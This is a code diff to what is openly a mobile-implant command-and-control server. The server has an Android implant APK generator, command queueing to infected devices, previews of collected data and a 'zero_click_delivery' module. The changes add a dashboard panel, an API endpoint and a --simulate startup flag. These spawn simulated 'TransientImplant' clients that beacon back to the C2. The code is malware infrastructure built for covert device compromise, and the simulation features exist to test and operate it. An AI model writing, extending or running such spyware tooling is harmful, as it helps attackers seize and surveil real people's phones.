@@ -438,13 +438,13 @@ class DeviceManager:
         conn.close()
         
         # Also notify dashboard via broadcast
-        self.broadcast_to_dashboards({
+        asyncio.create_task(self.broadcast_to_dashboards({
             "type": "new_data",
             "device_id": device_id,
             "data_type": data_type,
             "timestamp": entry["timestamp"],
             "preview": data[:100] + "..." if len(data) > 100 else data
-        })
+        }))
     
     def queue_command(self, device_id: str, command: dict) -> bool:
         """Queue a command for a specific device."""
@@ -986,6 +986,16 @@ DASHBOARD_HTML = r'''
             <div id="deliveryStatus" style="font-size:12px; color: var(--text-dim);">Ready...</div>
         </div>
 
+        <!-- Simulation Control -->
+        <div class="panel">
+            <h3><svg style="width:14px;height:14px;vertical-align:middle;margin-right:8px" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><circle cx="12" cy="12" r="10"></circle><line x1="12" y1="8" x2="12" y2="16"></line><line x1="8" y1="12" x2="16" y2="12"></line></svg> Simulation Control</h3>
+            <div style="display:flex; flex-direction: column; gap:10px; margin-bottom:16px;">
+                <input type="number" id="simCount" placeholder="Number of devices" value="1">
+                <button onclick="spawnSimulations()">Spawn Simulated Devices</button>
+            </div>
+            <div id="simStatus" style="font-size:12px; color: var(--text-dim);">Ready...</div>
+        </div>
+
         <!-- Command History -->
         <div class="panel">
             <h3><svg style="width:14px;height:14px;vertical-align:middle;margin-right:8px" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M12 8v4l3 3m6-3a9 9 0 11-18 0 9 9 0 0118 0z"></path></svg> Command History</h3>
@@ -1170,6 +1180,33 @@ async function executeDelivery() {
             }
         } else {
             statusDiv.textContent = `❌ Delivery failed: ${result.error || result.status}`;
+            statusDiv.style.color = 'var(--danger)';
+        }
+    } catch (e) {
+        statusDiv.textContent = `❌ Error: ${e.message}`;
+        statusDiv.style.color = 'var(--danger)';
+    }
+}
+
+async function spawnSimulations() {
+    const count = document.getElementById('simCount').value;
+    const statusDiv = document.getElementById('simStatus');
+
+    statusDiv.textContent = `⏳ Spawning ${count} device(s)...`;
+    statusDiv.style.color = 'var(--primary)';
+
+    try {
+        const res = await fetch('/api/simulation/spawn', {
+            method: 'POST',
+            headers: {'Content-Type': 'application/json'},
+            body: JSON.stringify({count})
+        });
+        const result = await res.json();
+        if (result.status === 'success') {
+            statusDiv.textContent = `✅ Successfully spawned ${result.count} device(s)`;
+            statusDiv.style.color = 'var(--success)';
+        } else {
+            statusDiv.textContent = `❌ Failed: ${result.error}`;
             statusDiv.style.color = 'var(--danger)';
         }
     } catch (e) {
@@ -1569,6 +1606,22 @@ class C2Server:
             success = self.device_mgr.queue_command(device_id, command)
             return web.json_response({"status": "queued" if success else "failed"})
 
+        elif path == "/api/simulation/spawn":
+            if request.method != "POST":
+                return web.json_response({"error": "method not allowed"}, status=405)
+
+            data = await request.json()
+            count = int(data.get("count", 1))
+
+            from zero_click_delivery import TransientImplant
+
+            for _ in range(count):
+                sim = TransientImplant(f"wss://localhost:{self.implant_port}/ws", self.enc_key)
+                asyncio.create_task(sim.run())
+
+            log.info(f"Spawned {count} managed simulation(s)")
+            return web.json_response({"status": "success", "count": count})
+
         elif path == "/api/delivery":
             if request.method != "POST":
                 return web.json_response({"error": "method not allowed"}, status=405)
@@ -1727,6 +1780,7 @@ class C2Server:
         dashboard_app.router.add_post('/api/tasks', self._handle_api)
         dashboard_app.router.add_post('/api/delivery', self._handle_api)
         dashboard_app.router.add_post('/api/command', self._handle_api)
+        dashboard_app.router.add_post('/api/simulation/spawn', self._handle_api)
         
         # SSL context
         ssl_ctx = self._create_ssl_context()
@@ -1876,6 +1930,8 @@ async def main():
                         help="Generate the Android implant APK")
     parser.add_argument("--generate-small-implant", action="store_true",
                         help="Generate a minimal native implant")
+    parser.add_argument("--simulate", type=int, default=0,
+                        help="Spawn specified number of simulated devices on startup")
     
     args = parser.parse_args()
     
@@ -1925,6 +1981,18 @@ async def main():
         cert_file=args.cert
     )
     
+    if args.simulate > 0:
+        from zero_click_delivery import TransientImplant
+        async def spawn_sims():
+            # Wait a bit for server to start
+            await asyncio.sleep(2)
+            for _ in range(args.simulate):
+                sim = TransientImplant(f"wss://localhost:{args.implant_port}/ws", server.enc_key)
+                asyncio.create_task(sim.run())
+            print(f"[+] Spawned {args.simulate} initial simulated device(s)")
+
+        asyncio.create_task(spawn_sims())
+
     await server.start()
 
 
